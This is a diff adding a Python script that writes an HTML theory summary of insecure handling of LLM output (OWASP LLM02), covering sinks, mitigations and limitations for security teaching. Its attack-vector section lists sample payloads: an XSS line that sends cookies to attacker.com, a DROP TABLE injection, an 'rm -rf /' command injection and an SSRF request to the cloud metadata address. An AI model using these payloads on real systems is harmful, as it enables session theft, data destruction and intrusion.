@@ -1,0 +1,82 @@
+html_content = """<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>LLM02 — Theory Summary</title>
+<style>
+  body { font-family: Tahoma, Arial, sans-serif; max-width: 850px; margin: 20px auto; padding: 0 20px; background: #fafafa; color: #222; line-height: 1.9; }
+  h1 { color: #b22222; border-bottom: 3px solid #b22222; padding-bottom: 8px; }
+  h2 { color: #1a4d8f; border-right: 4px solid #1a4d8f; padding-right: 10px; margin-top: 32px; }
+  code { background: #eee; padding: 1px 5px; border-radius: 3px; font-family: Consolas, monospace; }
+  pre { background: #2d2d2d; color: #f0f0f0; padding: 12px; border-radius: 6px; direction: ltr; text-align: left; overflow-x: auto; }
+  .box { background: #fff; border: 1px solid #ddd; border-radius: 6px; padding: 12px 15px; margin: 12px 0; }
+  .danger { border-left: 5px solid #b22222; background: #fdf0f0; }
+  .safe { border-left: 5px solid #2e7d32; background: #f0fdf0; }
+  .warn { border-left: 5px solid #e6a000; background: #fffbe6; }
+  table { border-collapse: collapse; width: 100%; margin: 12px 0; }
+  th, td { border: 1px solid #ccc; padding: 7px; text-align: left; }
+  th { background: #1a4d8f; color: #fff; }
+</style>
+</head>
+<body>
+
+<h1>🛡️ LLM02: Insecure Output Handling — Theory Summary</h1>
+
+<h2>1. Definition</h2>
+<div class="box danger">
+LLM output is passed to downstream systems (Sinks) without proper validation and sanitization.
+Root cause: <strong>Trust Fallacy</strong> — an LLM is a text generator, not a security filter.
+</div>
+
+<h2>2. Sink (Destination) and Attack Type</h2>
+<table>
+<tr><th>Sink</th><th>Attack</th></tr>
+<tr><td>Browser (HTML/JS)</td><td>XSS</td></tr>
+<tr><td>Database (SQL)</td><td>SQL Injection</td></tr>
+<tr><td>Operating System (Shell)</td><td>Command Injection</td></tr>
+<tr><td>Network (HTTP)</td><td>SSRF</td></tr>
+</table>
+
+<h2>3. Attack Vectors</h2>
+<div class="box danger">
+<p><strong>XSS:</strong></p>
+<pre>&lt;script&gt;alert('XSS')&lt;/script&gt;
+&lt;img src=x onerror="fetch('http://attacker.com/?c='+document.cookie)"&gt;</pre>
+<p><strong>SQLi:</strong> <code>'; DROP TABLE users; --</code></p>
+<p><strong>Command Injection:</strong> <code>; rm -rf /</code></p>
+<p><strong>SSRF:</strong> <code>http://169.254.169.254/</code></p>
+</div>
+
+<h2>4. Mitigation</h2>
+<div class="box safe">
+<p><strong>Golden Rule:</strong> Trust LLM output as much as you trust an unknown user's input (zero trust).</p>
+<ul>
+<li><strong>Output Encoding:</strong> HTML → <code>html.escape(text, quote=True)</code> | SQL → Parameterized Queries | Shell → Allowlist + Sandbox | URL → URL-Encoding</li>
+<li><strong>Strict Validation:</strong> expect integer → <code>int()</code>; expect JSON → <code>Pydantic</code>; unexpected output → Exception (Fail-Closed)</li>
+<li><strong>Sandboxing:</strong> run generated code in an isolated Docker/VM</li>
+<li><strong>Defense in Depth:</strong> Layer 1 Encoding, Layer 2 Validation, Layer 3 LLM-as-a-Judge</li>
+</ul>
+</div>
+
+<h2>5. Limitations</h2>
+<div class="box warn">
+<ul>
+<li>Encoding ≠ Validation (different contexts require different encodings).</li>
+<li>Regex is fragile against LLMs.</li>
+<li>Safe HTML (bold/list) requires a Sanitizer with an Allowlist, not raw HTML.</li>
+<li>Validation based on a small denylist causes False Positives (e.g., "2 &lt; 3" is rejected).</li>
+</ul>
+</div>
+
+<h2>6. Project Summary</h2>
+<div class="box">
+Sink = Browser | Attack = XSS | Layer 1 = HTML Encoding | Layer 2 = Strict Validation | Layer 3 = LLM-as-a-Judge
+</div>
+
+</body>
+</html>"""
+
+with open("/content/llm02_theory_summary_en.html", "w", encoding="utf-8") as f:
+    f.write(html_content)
+
+print("File saved: /content/llm02_theory_summary_en.html") 
